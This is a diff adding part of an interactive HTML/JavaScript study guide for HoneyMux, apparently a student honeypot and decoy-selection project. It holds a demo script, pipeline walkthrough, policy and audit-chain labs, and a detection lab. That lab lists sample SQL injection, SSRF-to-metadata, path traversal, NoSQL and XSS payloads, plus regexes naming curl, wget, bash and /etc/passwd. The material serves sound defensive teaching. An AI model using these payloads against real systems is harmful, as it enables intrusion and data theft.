+          <div class="demo-step"><div class="demo-time">0:45 – 1:45</div><div><strong>Trigger real detections:</strong> Search <code>' OR '1'='1' --</code> in the catalog, try 3–5 invalid portal logins, and hit <code>/.env</code> or <code>/backups/db.sql</code>.</div></div>
+          <div class="demo-step"><div class="demo-time">1:45 – 2:45</div><div><strong>Create &amp; sync a live bait:</strong> In Bait Studio, create <em>Fake Credentials / Canary Token</em> at <code>/secrets/service_tokens.json</code>, then open that route on NovaCampus to show live trigger tracking.</div></div>
+          <div class="demo-step"><div class="demo-time">2:45 – 3:45</div><div><strong>Review the Attack Story:</strong> Point out how events merged inside the 6-hour window into one <code>HM-1001+</code> incident with Observed / Inferred / Unknown sections and redacted evidence.</div></div>
+          <div class="demo-step"><div class="demo-time">3:45 – 4:30</div><div><strong>Run Attack Replay:</strong> Play back the recorded session offline and highlight the bait hit frame and completeness label.</div></div>
+          <div class="demo-step"><div class="demo-time">4:30 – 5:00</div><div><strong>Show Research Rigor:</strong> Demonstrate Scope Gate 5.6 blocking KVM above 75% CPU, compare Rule vs LogReg vs GBDT metrics (with Wilson 95% CI), and run the SHA-256 tamper self-test.</div></div>
+        </div>
+
+        <h2>10 Deep Examiner / Paper Defense Questions</h2>
+        <div id="qaList"></div>
+
+        <div class="callout" style="margin-top:18px;">
+          <strong>Save offline copies:</strong> Use <strong>Download HTML File</strong> in the sidebar to save this full interactive guide locally, or <strong>Print / Save as PDF</strong> to generate a clean printable PDF with every chapter and Q&amp;A answer expanded.
+        </div>
+
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('schema')">← Database &amp; API Map</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('welcome')">Back to Chapter 01</button>
+        </div>
+      </section>
+    </main>
+  </div>
+
+  <script>
+    const CHAPTER_GROUPS = [
+      { label: 'Foundations', items: [
+        { id: 'welcome', num: '01', title: 'Welcome & Big Picture' },
+        { id: 'pipeline', num: '02', title: 'Live Pipeline Walkthrough' },
+      ]},
+      { label: 'Detection, ML & Policy', items: [
+        { id: 'detection', num: '03', title: 'Detection Rules & 12 Features' },
+        { id: 'ml', num: '04', title: 'ML Engine & Evaluation Rigor' },
+        { id: 'policy', num: '05', title: 'Policy & Decoy Engine Lab' },
+        { id: 'consistency', num: '06', title: 'Consistency Engine & Drift' },
+        { id: 'audit', num: '07', title: 'SHA-256 Audit Chain Lab' },
+      ]},
+      { label: 'HoneyMux 2.0 & Security', items: [
+        { id: 'v2', num: '08', title: 'HoneyMux 2.0 Deep Internals' },
+        { id: 'security', num: '09', title: 'Redaction, Privacy & RBAC' },
+      ]},
+      { label: 'Reference & Defense', items: [
+        { id: 'codebase', num: '10', title: 'Architecture & Codebase Map' },
+        { id: 'schema', num: '11', title: 'Database (22 Tables) & API' },
+        { id: 'defense', num: '12', title: 'Demo Script & Viva Q&A' },
+      ]},
+    ];
+    const CHAPTERS = CHAPTER_GROUPS.flatMap((g) => g.items);
+
+    const STORAGE_KEY = 'honeymux_deep_tour_done_v2';
+    let completed = new Set();
+    try {
+      const saved = JSON.parse(localStorage.getItem(STORAGE_KEY) || '[]');
+      if (Array.isArray(saved)) completed = new Set(saved);
+    } catch (_) {}
+
+    let currentChapter = 'welcome';
+    function saveCompleted() { try { localStorage.setItem(STORAGE_KEY, JSON.stringify([...completed])); } catch (_) {} }
+
+    function downloadThisHtml() {
+      // If hosted on the live HoneyMux server, use ?dl=1 attachment header for clean instant download
+      if (location.protocol.startsWith('http') && location.pathname.includes('honeymux_interactive_tour.html')) {
+        const a = document.createElement('a');
+        a.href = location.pathname + '?dl=1';
+        a.download = 'honeymux_interactive_tour.html';
+        document.body.appendChild(a);
+        a.click();
+        a.remove();
+        return;
+      }
+      const blob = new Blob(['<!doctype html>\n' + document.documentElement.outerHTML], { type: 'text/html;charset=utf-8' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = 'honeymux_interactive_tour.html';
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+      setTimeout(() => URL.revokeObjectURL(url), 1000);
+    }
+    document.getElementById('downloadHtmlBtn').addEventListener('click', downloadThisHtml);
+    document.getElementById('downloadTopBtn').addEventListener('click', downloadThisHtml);
+
+    function renderNav() {
+      const container = document.getElementById('navContainer');
+      const query = (document.getElementById('searchInput').value || '').trim().toLowerCase();
+      container.innerHTML = '';
+      CHAPTER_GROUPS.forEach((grp) => {
+        const lbl = document.createElement('div');
+        lbl.className = 'nav-group-label';
+        lbl.textContent = grp.label;
+        container.appendChild(lbl);
+        const list = document.createElement('div');
+        list.className = 'nav-list';
+        grp.items.forEach((ch) => {
+          const sec = document.querySelector(`.chapter[data-id="${ch.id}"]`);
+          const hay = (ch.title + ' ' + (sec?.dataset.keywords || '') + ' ' + (sec?.textContent || '')).toLowerCase();
+          const match = !query || hay.includes(query);
+          const btn = document.createElement('button');
+          btn.type = 'button';
+          btn.className = 'nav-btn' + (ch.id === currentChapter ? ' active' : '') + (completed.has(ch.id) ? ' done' : '') + (!match ? ' dimmed' : '');
+          btn.onclick = () => goChapter(ch.id);
+          btn.innerHTML = `<span class="nav-num">${completed.has(ch.id) ? '✓' : ch.num}</span><span class="nav-title">${ch.title}</span>`;
+          list.appendChild(btn);
+        });
+        container.appendChild(list);
+      });
+      document.getElementById('progressFill').style.width = Math.round((completed.size / CHAPTERS.length) * 100) + '%';
+      document.getElementById('progressLabel').textContent = `${completed.size} / ${CHAPTERS.length} done`;
+      const cur = CHAPTERS.find((c) => c.id === currentChapter);
+      document.getElementById('breadcrumb').textContent = `Chapter ${cur.num} / ${cur.title}`;
+      document.getElementById('markDoneBtn').textContent = completed.has(currentChapter) ? 'Completed ✓' : 'Mark complete';
+    }
+
+    function goChapter(id) {
+      if (!CHAPTERS.some((c) => c.id === id)) return;
+      currentChapter = id;
+      document.querySelectorAll('.chapter').forEach((s) => s.classList.toggle('active', s.dataset.id === id));
+      document.getElementById('sidebar').classList.remove('open');
+      renderNav();
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    document.getElementById('markDoneBtn').addEventListener('click', () => {
+      if (completed.has(currentChapter)) completed.delete(currentChapter);
+      else completed.add(currentChapter);
+      saveCompleted(); renderNav();
+    });
+    document.getElementById('resetProgressBtn').addEventListener('click', () => { completed.clear(); saveCompleted(); renderNav(); });
+    document.getElementById('searchInput').addEventListener('input', renderNav);
+    document.getElementById('menuBtn').addEventListener('click', () => document.getElementById('sidebar').classList.toggle('open'));
+    document.addEventListener('keydown', (e) => {
+      if (['INPUT', 'TEXTAREA', 'SELECT'].includes(document.activeElement?.tagName)) return;
+      const idx = CHAPTERS.findIndex((c) => c.id === currentChapter);
+      if (e.key === 'ArrowRight' && idx < CHAPTERS.length - 1) goChapter(CHAPTERS[idx + 1].id);
+      if (e.key === 'ArrowLeft' && idx > 0) goChapter(CHAPTERS[idx - 1].id);
+    });
+
+    /* ---------- 02: PIPELINE STEPPER ---------- */
+    const SCENARIOS = [
+      { id: 'sqli', label: 'SQLi Catalog Search', summary: "A visitor searches ' OR '1'='1' -- inside NovaCampus Course Catalog.", steps: [
+        { name: 'Target Website', file: 'novacampus-portal/server.js', action: 'Handles search safely with zero SQL execution, then forwards redacted event via X-Aegis-Key to POST /api/ingest/site.', payload: { website: 'novacampus', event_type: 'catalog_search', path: "/api/courses?q=' OR '1'='1' --", status: 200 } },
+        { name: 'Event Collector', file: 'src/engine/eventCollector.ts', action: 'Validates strict UTC timestamp, pseudonymizes IP with HMAC salt, matches EXPLOIT_RULES[sqli].', payload: { source_pseudonym: 'vis_a91f4c2b', exploit_indicator: true, exploit_type: 'sqli', path_category: 'general' } },
+        { name: 'Session Manager', file: 'src/engine/sessionManager.ts', action: 'Buckets event into 30-min persistent session_id and 15-min inactivity window scoped strictly to novacampus.', payload: { session_id: 'sess_88a41f0c2e', bucket_minutes: 30, website_scoped: true } },
+        { name: 'Feature Extractor', file: 'src/engine/featureExtractor.ts', action: 'Computes the 12 ML features including sliding 60s window rate and composite session_depth_score.', payload: { event_count: 3, exploit_pattern_count: 1, window_events_per_min: 12, session_depth_score: 0.44 } },
+        { name: 'ML Profiler', file: 'src/engine/behaviourProfiler.ts', action: 'Runs active GBDT model (with K-Means OOD check & rule fallback) to classify stage + confidence.', payload: { stage: 'exploitation', confidence: 0.91, profiler_mode: 'gbdt_lightgbm_v1', anomaly_flagged: true } },
+        { name: 'Policy Engine', file: 'src/engine/selectionPolicy.ts', action: 'Applies 6 safety gates before scoring surviving decoys with w1·B + w2·C + w3·T − w4·K.', payload: { selected_decoy: 'vuln_web_api', score: 0.858, rejected: ['isolated_kvm_vm (GATE_SCOPE_5_6_DENY)'] } },
+        { name: 'Audit Logger', file: 'src/engine/auditLogger.ts', action: 'Sorts keys recursively with canonicalizeValue(), links prev_hash, stores SHA-256 record_hash.', payload: { prev_hash: '7c4e91...b820', record_hash: '3f19d0...e44a', canonical_sorted: true } },
+        { name: 'Story & Replay', file: 'src/server/services/v2PipelineService.ts', action: 'Merges into existing 6-hour incident HM-1001+, saves deterministic Observed/Inferred/Unknown summary & replay blocks.', payload: { incident_id: 'HM-1001', recording_level: 'metadata_enhanced', redacted: true } },
+      ]},
+      { id: 'brute', label: 'Failed Login Burst', summary: 'A script submits 6 invalid credentials to NovaCampus login in 12 seconds.', steps: [
+        { name: 'Target Website', file: 'novacampus-portal/server.js', action: 'Returns HTTP 401 and strips password before calling HoneyMux ingestion API.', payload: { path: '/api/auth/login', email: 'demo.student@novacampus.edu', password: '[REDACTED]', status: 401 } },
+        { name: 'Event Collector', file: 'src/engine/eventCollector.ts', action: 'Categorizes path as login and records auth_outcome="failed".', payload: { path_category: 'login', auth_outcome: 'failed', event_stage_hint: 'credential_probing' } },
+        { name: 'Session Manager', file: 'src/engine/sessionManager.ts', action: 'Groups all 6 attempts under one session so auth_failure_ratio reflects the burst.', payload: { session_id: 'sess_4d01e7b2aa', event_count: 6 } },
+        { name: 'Feature Extractor', file: 'src/engine/featureExtractor.ts', action: 'Sets auth_attempts=6, auth_failure_ratio=1.0, window_events_per_min=30.', payload: { auth_attempts: 6, auth_failure_ratio: 1.0, window_events_per_min: 30, session_depth_score: 0.24 } },
+        { name: 'ML Profiler', file: 'src/engine/behaviourProfiler.ts', action: 'Classifies burst as credential_probing with high confidence.', payload: { stage: 'credential_probing', confidence: 0.94 } },
+        { name: 'Policy Engine', file: 'src/engine/selectionPolicy.ts', action: 'Selects Cowrie SSH/Telnet medium decoy for credential probing (or low-tier fallback if CPU > 85%).', payload: { selected_decoy: 'cowrie_ssh', score: 0.812 } },
+        { name: 'Audit Logger', file: 'src/engine/auditLogger.ts', action: 'Appends canonical SHA-256 record chained to the previous decision.', payload: { record_hash: '9a05c1...71e2' } },
+        { name: 'Story & Replay', file: 'src/server/services/v2PipelineService.ts', action: 'Appends all 6 events to one Attack Story (no duplicate incident spam!) with 0 passwords stored.', payload: { merged_into_existing: true, passwords_stored: 0 } },
+      ]},
+      { id: 'canary', label: 'Digital Bait Hit', summary: 'A visitor opens a synced Bait Studio canary at /secrets/service_tokens.json.', steps: [
+        { name: 'Target Website', file: 'novacampus-portal/server.js', action: 'Matches dynamic bait synced from GET /api/baits/active, returns strictly fictional token JSON.', payload: { bait_id: 'bait_tokens_01', path: '/secrets/service_tokens.json', real_secret: false } },
+        { name: 'Event Collector', file: 'src/engine/eventCollector.ts', action: 'Flags canary path and secrets_canary category.', payload: { is_canary_path: true, path_category: 'secrets_canary' } },
+        { name: 'Session Manager', file: 'src/engine/sessionManager.ts', action: 'Links bait hit to the visitor\'s existing session.', payload: { session_id: 'sess_71bc092fe1', prior_events: 4 } },
+        { name: 'Feature Extractor', file: 'src/engine/featureExtractor.ts', action: 'Updates request_path_diversity and stage_transitions.', payload: { request_path_diversity: 5, stage_transitions: 1 } },
+        { name: 'ML Profiler', file: 'src/engine/behaviourProfiler.ts', action: 'Elevates stage based on canary access + prior probes.', payload: { stage: 'exploitation', confidence: 0.87 } },
+        { name: 'Policy Engine', file: 'src/engine/selectionPolicy.ts', action: 'Selects vuln_web_api while keeping high-interaction KVM gated under Scope Gate 5.6.', payload: { selected_decoy: 'vuln_web_api', score: 0.831 } },
+        { name: 'Audit Logger', file: 'src/engine/auditLogger.ts', action: 'Records immutable SHA-256 chain entry.', payload: { record_hash: '5b41e8...09c3' } },
+        { name: 'Story & Replay', file: 'src/server/services/baitService.ts', action: 'Increments trigger_count, inserts bait_interactions row, attaches warning bait_marker to Replay.', payload: { bait_trigger_count: 1, replay_marker: 'bait_marker' } },
+      ]},
+      { id: 'normal', label: 'Benign Student Visit', summary: 'A student browses courses, checks library hours, and logs in successfully.', steps: [
+        { name: 'Target Website', file: 'novacampus-portal/server.js', action: 'Serves normal pages from catalog.json with zero impact.', payload: { path: '/catalog', status: 200 } },
+        { name: 'Event Collector', file: 'src/engine/eventCollector.ts', action: 'Zero exploit matches; benign path category.', payload: { exploit_indicator: false, path_category: 'general' } },
+        { name: 'Session Manager', file: 'src/engine/sessionManager.ts', action: 'Tracks normal session duration.', payload: { event_count: 4, session_duration_sec: 85 } },
+        { name: 'Feature Extractor', file: 'src/engine/featureExtractor.ts', action: 'Low depth score, 0 exploits, 0 failed auths, 0 IDOR sequences.', payload: { session_depth_score: 0.11, idor_detected: false, dos_flood_detected: false } },
+        { name: 'ML Profiler', file: 'src/engine/behaviourProfiler.ts', action: 'Classifies traffic cleanly as benign.', payload: { stage: 'benign', confidence: 0.96 } },
+        { name: 'Policy Engine', file: 'src/engine/selectionPolicy.ts', action: 'Assigns minimal low-cost baseline opencanary_low (K=0.10).', payload: { selected_decoy: 'opencanary_low' } },
+        { name: 'Audit Logger', file: 'src/engine/auditLogger.ts', action: 'Logs decision so benchmarks remain unbiased.', payload: { record_hash: 'c209f7...44a1' } },
+        { name: 'Story & Replay', file: 'src/server/services/v2PipelineService.ts', action: 'Creates NO incident—preventing alert fatigue.', payload: { incident_created: false } },
+      ]},
+    ];
+    let activeScenarioId = 'sqli', activeStepIdx = 0;
+    function renderPipeline() {
+      const tabs = document.getElementById('scenarioTabs');
+      tabs.innerHTML = '';
+      SCENARIOS.forEach((sc) => {
+        const b = document.createElement('button');
+        b.type = 'button'; b.className = 'tab-btn' + (sc.id === activeScenarioId ? ' active' : '');
+        b.textContent = sc.label; b.onclick = () => { activeScenarioId = sc.id; activeStepIdx = 0; renderPipeline(); };
+        tabs.appendChild(b);
+      });
+      const sc = SCENARIOS.find((s) => s.id === activeScenarioId);
+      const grid = document.getElementById('pipelineSteps'); grid.innerHTML = '';
+      sc.steps.forEach((st, idx) => {
+        const b = document.createElement('button'); b.type = 'button';
+        b.className = 'pipe-step' + (idx === activeStepIdx ? ' active' : '') + (idx < activeStepIdx ? ' passed' : '');
+        b.onclick = () => { activeStepIdx = idx; renderPipeline(); };
+        b.innerHTML = `<div class="pipe-idx">STEP 0${idx + 1}</div><div class="pipe-name">${st.name}</div><div class="pipe-file">${st.file.split('/').pop()}</div>`;
+        grid.appendChild(b);
+      });
+      const step = sc.steps[activeStepIdx];
+      document.getElementById('pipelineDetail').innerHTML = `
+        <div style="display:flex;flex-wrap:wrap;justify-content:space-between;align-items:center;gap:8px;margin-bottom:8px;">
+          <div><div class="mono" style="font-size:10.5px;color:var(--teal);">${sc.label.toUpperCase()} · STEP 0${activeStepIdx + 1}/08</div><h3 style="font-size:17px;margin-top:2px;">${step.name}</h3></div>
+          <code>${step.file}</code>
+        </div>
+        <p style="font-size:13px;color:var(--muted);margin-bottom:8px;"><strong>Scenario:</strong> ${sc.summary}</p>
+        <p style="font-size:13.8px;color:var(--text-bright);margin-bottom:10px;">${step.action}</p>
+        <pre><code>${JSON.stringify(step.payload, null, 2)}</code></pre>
+        <div style="display:flex;justify-content:space-between;margin-top:10px;">
+          <button class="btn btn-sm" type="button" ${activeStepIdx === 0 ? 'disabled style="opacity:.4;cursor:not-allowed;"' : ''} onclick="activeStepIdx=Math.max(0,activeStepIdx-1);renderPipeline();">← Previous</button>
+          <button class="btn btn-primary btn-sm" type="button" onclick="activeStepIdx=(activeStepIdx+1)%8;renderPipeline();">${activeStepIdx === 7 ? 'Restart ↻' : 'Next Step →'}</button>
+        </div>`;
+    }
+
+    /* ---------- 03: LIVE REGEX & COMMAND FAMILY LAB ---------- */
+    const EXPLOIT_RULES = [
+      { name: 'sqli', regex: /(\bunion\s+select\b|\bor\s+'1'='1'|drop\s+table|--\s*$)/i },
+      { name: 'nosql_injection', regex: /(\$ne|\$gt|\$where|\$regex)(?=$|[^a-z0-9_])/i },
+      { name: 'xxe', regex: /(<!doctype\b|<!entity\b|system\s+["']file:\/\/)/i },
+      { name: 'ssrf', regex: /(\blocalhost\b|\b127\.0\.0\.1\b|\b169\.254\.169\.254\b|file:\/\/|gopher:\/\/)/i },
+      { name: 'path_traversal', regex: /(\.\.\/|\.\.\\|\/etc\/passwd|win\.ini|\.env\b)/i },
+      { name: 'xss', regex: /(<script\b|javascript:|onerror\s*=|onload\s*=)/i },
+      { name: 'cmd_injection', regex: /(;\s*(cat|id|whoami|wget|curl)\b|\|\s*(sh|bash)\b)/i },
+      { name: 'open_redirect', regex: /((?:redirect|redirect_uri|next|return|return_to|goto|url)\s*=\s*(?:https?:\/\/|\/\/|https?%3a%2f%2f))/i },
+      { name: 'api_abuse', regex: /(["']?(?:is_?admin|isadmin|role)["']?\s*[:=]\s*["']?(?:true|admin|superadmin|root)|limit\s*=\s*(?:[5-9]\d{2,}|\d{4,})|\/api\/v\d+\/(?:internal|debug|export-all|admin))/i },
+    ];
+    const SAMPLE_PAYLOADS = [
+      { label: 'SQLi', val: "GET /api/courses?q=1' OR '1'='1' --" },
+      { label: 'SSRF', val: 'GET /fetch?url=http://169.254.169.254/latest/meta-data' },
+      { label: 'Path Traversal', val: 'GET /downloads/../../etc/passwd' },
+      { label: 'NoSQL', val: 'POST /auth {"user":{"$ne":null}}' },
+      { label: 'XSS', val: '<img src=x onerror=alert(1)>' },
+      { label: 'API Abuse', val: 'GET /api/v1/export-all?limit=5000' },
+      { label: 'Benign', val: 'GET /catalog/computer-science' },
+    ];
+    function evalRegexLab() {
+      const txt = document.getElementById('regexInput').value || '';
+      const cmd = (document.getElementById('cmdInput').value || '').toLowerCase();
+      const matched = EXPLOIT_RULES.filter((r) => r.regex.test(txt)).map((r) => r.name);
+      document.getElementById('regexResult').innerHTML = matched.length
+        ? `<div class="status-text bad">MATCHED EXPLOIT RULE(S)</div><div class="mono" style="margin-top:5px;font-size:12.5px;color:var(--text-bright);">${matched.join(', ')}</div><div style="font-size:11.8px;color:var(--muted);margin-top:4px;">First rule returned by <code>detectExploitIndicator()</code>: <code>${matched[0]}</code></div>`
+        : `<div class="status-text ok">NO EXPLOIT RULE MATCHED</div><div style="font-size:12px;color:var(--muted);margin-top:4px;">Classified as <code>type: "none"</code> (benign or handled by sequence detectors).</div>`;
+      let fam = 'none';
+      if (cmd) {
+        if (/(whoami|\bid\b|uname|netstat|ps\b|ss\b|ip\s+addr|ifconfig)/.test(cmd)) fam = 'host_discovery';
+        else if (/(wget|curl|chmod|sudo|su\b|passwd|chown)/.test(cmd)) fam = 'priv_esc_or_download';
+        else if (/(cat\s+\/etc|ls\s+|find\s+|grep\s+)/.test(cmd)) fam = 'credential_or_file_enum';
+        else fam = 'general_shell';
+      }
+      document.getElementById('cmdResult').innerHTML = `<div class="status-text ${fam === 'none' ? 'ok' : 'warn'}">COMMAND FAMILY: ${fam}</div><div style="font-size:12px;color:var(--muted);margin-top:4px;">${fam === 'none' ? 'No shell command provided.' : 'Non-empty command family hints <code>event_stage_hint = "post_compromise"</code>.'}</div>`;
+    }
+    const pTabs = document.getElementById('payloadSamples');
+    SAMPLE_PAYLOADS.forEach((s) => {
+      const b = document.createElement('button'); b.type = 'button'; b.className = 'tab-btn'; b.textContent = s.label;
+      b.onclick = () => { document.getElementById('regexInput').value = s.val; evalRegexLab(); };
+      pTabs.appendChild(b);
+    });
+    document.getElementById('regexInput').addEventListener('input', evalRegexLab);
+    document.getElementById('cmdInput').addEventListener('input', evalRegexLab);
+
+    /* ---------- 05: POLICY LAB ---------- */
+    const DECOYS = [
+      { id: 'opencanary_low', name: 'OpenCanary Port Sweep', tier: 'low', services: ['port_sweep', 'ftp', 'http', 'ssh'], zones: ['dmz', 'internal', 'research_lab'], T: 0.45, K: 0.10 },
+      { id: 'cowrie_ssh', name: 'Cowrie SSH/Telnet', tier: 'medium', services: ['ssh', 'telnet'], zones: ['dmz', 'internal'], T: 0.80, K: 0.30 },
+      { id: 'vuln_web_api', name: 'Vulnerable Web API', tier: 'medium', services: ['http_api', 'http'], zones: ['dmz'], T: 0.82, K: 0.35 },
+      { id: 'isolated_kvm_vm', name: 'Isolated High-Interaction KVM', tier: 'high', services: ['ssh', 'http_api', 'multi'], zones: ['research_lab'], T: 0.96, K: 0.85 },
+    ];
+    const FIT = {
+      opencanary_low: { reconnaissance: 0.92, credential_probing: 0.45, exploitation: 0.25, post_compromise: 0.15, benign: 0.88 },
+      cowrie_ssh: { reconnaissance: 0.40, credential_probing: 0.95, exploitation: 0.55, post_compromise: 0.90, benign: 0.28 },
+      vuln_web_api: { reconnaissance: 0.50, credential_probing: 0.62, exploitation: 0.95, post_compromise: 0.45, benign: 0.34 },
+      isolated_kvm_vm: { reconnaissance: 0.20, credential_probing: 0.60, exploitation: 0.82, post_compromise: 0.98, benign: 0.05 },
+    };
+    function evaluatePolicyLab() {
+      const stage = document.getElementById('polStage').value;
+      const zone = document.getElementById('polZone').value;
+      const service = document.getElementById('polService').value;
+      const cpu = Number(document.getElementById('polCpu').value) / 100;
+      const highApproved = document.getElementById('polHighApproved').checked;
+      const raw = { w1: +document.getElementById('w1').value, w2: +document.getElementById('w2').value, w3: +document.getElementById('w3').value, w4: +document.getElementById('w4').value };
+      const sum = raw.w1 + raw.w2 + raw.w3 + raw.w4 || 1;
+      const w = { w1: raw.w1 / sum, w2: raw.w2 / sum, w3: raw.w3 / sum, w4: raw.w4 / sum };
+      document.getElementById('polStageVal').textContent = stage;
+      document.getElementById('polCpuVal').textContent = Math.round(cpu * 100) + '%';
+      document.getElementById('w1Val').textContent = w.w1.toFixed(2);
+      document.getElementById('w2Val').textContent = w.w2.toFixed(2);
+      document.getElementById('w3Val').textContent = w.w3.toFixed(2);
+      document.getElementById('w4Val').textContent = w.w4.toFixed(2);
+      const evaluated = [], gated = [];
+      DECOYS.forEach((d) => {
+        if (d.tier === 'high' && !highApproved) { gated.push({ ...d, reason: 'GATE_SCOPE_5_6_DENY' }); return; }
+        if ((d.tier === 'high' || d.tier === 'medium') && cpu > 0.85) { gated.push({ ...d, reason: `GATE_RESOURCE_CAP (CPU ${Math.round(cpu * 100)}% > 85%)` }); return; }
+        if (d.tier === 'high' && cpu > 0.75) { gated.push({ ...d, reason: `GATE_HIGH_TIER_CPU_CAP (CPU ${Math.round(cpu * 100)}% > 75%)` }); return; }
+        const B = FIT[d.id][stage] ?? 0.4;
+        let C = (d.zones.includes(zone) ? 0.35 : 0) + (d.services.includes(service) ? 0.32 : 0) + (stage === 'benign' ? (d.tier === 'low' ? 0.25 : 0.04) : (d.tier !== 'low' ? 0.25 : 0.10)) + 0.04;
+        C = Math.min(1, Number(C.toFixed(3)));
+        evaluated.push({ ...d, B, C, score: Number((w.w1 * B + w.w2 * C + w.w3 * d.T - w.w4 * d.K).toFixed(4)) });
+      });
+      evaluated.sort((a, b) => b.score - a.score);
+      const winner = evaluated[0];
+      document.getElementById('polWinnerName').textContent = winner ? winner.name : 'opencanary_low (fallback)';
+      document.getElementById('polWinnerScore').textContent = winner ? winner.score.toFixed(3) : '0.000';
+      document.getElementById('polRationale').textContent = winner
+        ? `Normalized weights sum=1.00. Winner ${winner.id} (B=${winner.B.toFixed(2)}, C=${winner.C.toFixed(2)}, T=${winner.T.toFixed(2)}, K=${winner.K.toFixed(2)}). ${gated.length} gated.`
+        : 'All candidates gated; safe fallback to opencanary_low.';
+      const maxS = Math.max(0.01, ...evaluated.map((e) => e.score));
+      const tbody = document.getElementById('polTableBody'); tbody.innerHTML = '';
+      evaluated.forEach((e, i) => {
+        const pct = Math.max(4, Math.round((Math.max(0, e.score) / maxS) * 100));
+        tbody.innerHTML += `<tr class="${i === 0 ? 'winner' : ''}"><td><strong>${e.name}</strong><div class="mono" style="font-size:10.5px;color:var(--dim);">${e.id}</div></td><td class="mono">${e.tier}</td><td class="mono tabular"><strong>${e.score.toFixed(3)}</strong>${i === 0 ? ' · WIN' : ''}<div class="score-bar-track"><div class="score-bar-fill" style="width:${pct}%"></div></div></td><td class="mono" style="font-size:11px;color:var(--muted);">B:${e.B.toFixed(2)} C:${e.C.toFixed(2)}<br/>T:${e.T.toFixed(2)} K:${e.K.toFixed(2)}</td></tr>`;
+      });
+      gated.forEach((g) => {
+        tbody.innerHTML += `<tr class="gated"><td><strong>${g.name}</strong></td><td class="mono">${g.tier}</td><td colspan="2" class="mono" style="font-size:11px;color:var(--amber);">BLOCKED: ${g.reason}</td></tr>`;
+      });
+    }
+    ['polStage', 'polZone', 'polService', 'polCpu', 'polHighApproved', 'polStrictEgress', 'w1', 'w2', 'w3', 'w4'].forEach((id) => document.getElementById(id).addEventListener('input', evaluatePolicyLab));
+
+    /* ---------- 07: SHA-256 CHAIN LAB ---------- */
+    const GENESIS = '0'.repeat(64);
+    function canonicalize(v) {
+      if (v === null || typeof v !== 'object') return v;
+      if (Array.isArray(v)) return v.map(canonicalize);
+      const out = {}; Object.keys(v).sort().forEach((k) => { if (v[k] !== undefined) out[k] = canonicalize(v[k]); }); return out;
+    }
+    async function sha256Hex(str) {
+      if (window.crypto && crypto.subtle) {
+        const buf = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(str));
+        return Array.from(new Uint8Array(buf)).map((b) => b.toString(16).padStart(2, '0')).join('');
+      }
+      let h1 = 0xdeadbeef, h2 = 0x41c6ce57;
+      for (let i = 0; i < str.length; i++) { const ch = str.charCodeAt(i); h1 = Math.imul(h1 ^ ch, 2654435761); h2 = Math.imul(h2 ^ ch, 1597334677); }
+      return ((h1 >>> 0).toString(16).padStart(8, '0') + (h2 >>> 0).toString(16).padStart(8, '0')).repeat(4);
+    }
+    let chainRecords = [], chainCheck = [];
+    async function initChain() {
+      const seeds = [
+        { decision_id: 'dec-1001', session_id: 'sess_9204', selected_decoy: 'opencanary_low', stage: 'benign', score: 0.728 },
+        { decision_id: 'dec-1002', session_id: 'sess_8842', selected_decoy: 'vuln_web_api', stage: 'exploitation', score: 0.858 },
+        { decision_id: 'dec-1003', session_id: 'sess_9011', selected_decoy: 'cowrie_ssh', stage: 'credential_probing', score: 0.812 },
+      ];
+      chainRecords = []; let prev = GENESIS;
+      for (const s of seeds) {
+        const payload = { ...s, prev_hash: prev };
+        const hash = await sha256Hex(JSON.stringify(canonicalize(payload)));
+        chainRecords.push({ ...payload, record_hash: hash }); prev = hash;
+      }
+      await verifyChain();
+    }
+    async function verifyChain() {
+      chainCheck = []; let brokenAt = -1;
+      for (let i = 0; i < chainRecords.length; i++) {
+        const rec = chainRecords[i], expectedPrev = i === 0 ? GENESIS : chainRecords[i - 1].record_hash;
+        const { record_hash, ...body } = rec;
+        const recomputed = await sha256Hex(JSON.stringify(canonicalize(body)));
+        if (rec.prev_hash !== expectedPrev || recomputed !== record_hash) {
+          if (brokenAt === -1) brokenAt = i;
+          chainCheck.push({ state: 'broken', reason: recomputed !== record_hash ? 'Hash mismatch!' : 'prev_hash broken!', recomputed });
+        } else if (brokenAt !== -1) chainCheck.push({ state: 'cascade', reason: 'Upstream tamper affects this record', recomputed });
+        else chainCheck.push({ state: 'valid', reason: 'Verified SHA-256 & prev_hash link', recomputed });
+      }
+      renderChain(brokenAt);
+    }
+    function renderChain(brokenAt) {
+      const st = document.getElementById('chainStatusText');
+      st.className = 'status-text ' + (brokenAt === -1 ? 'ok' : 'bad');
+      st.textContent = brokenAt === -1 ? `VALID — All ${chainRecords.length} records match canonical SHA-256 hashes` : `TAMPER DETECTED at Record #${brokenAt + 1} (${chainRecords[brokenAt].decision_id})`;
+      const list = document.getElementById('chainList'); list.innerHTML = '';
+      chainRecords.forEach((rec, i) => {
+        const chk = chainCheck[i], div = document.createElement('div');
+        div.className = 'chain-block ' + chk.state;
+        const lCls = chk.state === 'valid' ? 'ok' : chk.state === 'broken' ? 'bad' : 'warn';
+        div.innerHTML = `
+          <div style="display:flex;flex-wrap:wrap;justify-content:space-between;gap:8px;">
+            <strong class="mono" style="font-size:12.6px;color:var(--text-bright);">Record #${i + 1} · ${rec.decision_id}</strong>
+            <span class="status-text ${lCls}">${chk.reason}</span>
+          </div>
+          <div class="grid-3" style="margin-top:8px;gap:8px;">
+            <input type="text" value="${rec.session_id}" data-idx="${i}" data-field="session_id" />
+            <input type="text" value="${rec.selected_decoy}" data-idx="${i}" data-field="selected_decoy" />
+            <input type="text" value="${rec.stage}" data-idx="${i}" data-field="stage" />
+          </div>
+          <div class="hash-line"><strong>prev_hash:</strong> ${rec.prev_hash}</div>
+          <div class="hash-line"><strong>stored_hash:</strong> ${rec.record_hash}</div>
+          ${chk.state === 'broken' ? `<div class="hash-line" style="color:var(--rose);"><strong>recomputed:</strong> ${chk.recomputed}</div>` : ''}`;
+        list.appendChild(div);
+      });
+      list.querySelectorAll('input[data-idx]').forEach((inp) => inp.addEventListener('change', (e) => { chainRecords[+e.target.dataset.idx][e.target.dataset.field] = e.target.value; }));
+    }
+    document.getElementById('tamperBtn').addEventListener('click', () => { if (chainRecords[1]) { chainRecords[1].selected_decoy = chainRecords[1].selected_decoy === 'opencanary_low' ? 'vuln_web_api' : 'opencanary_low'; verifyChain(); } });
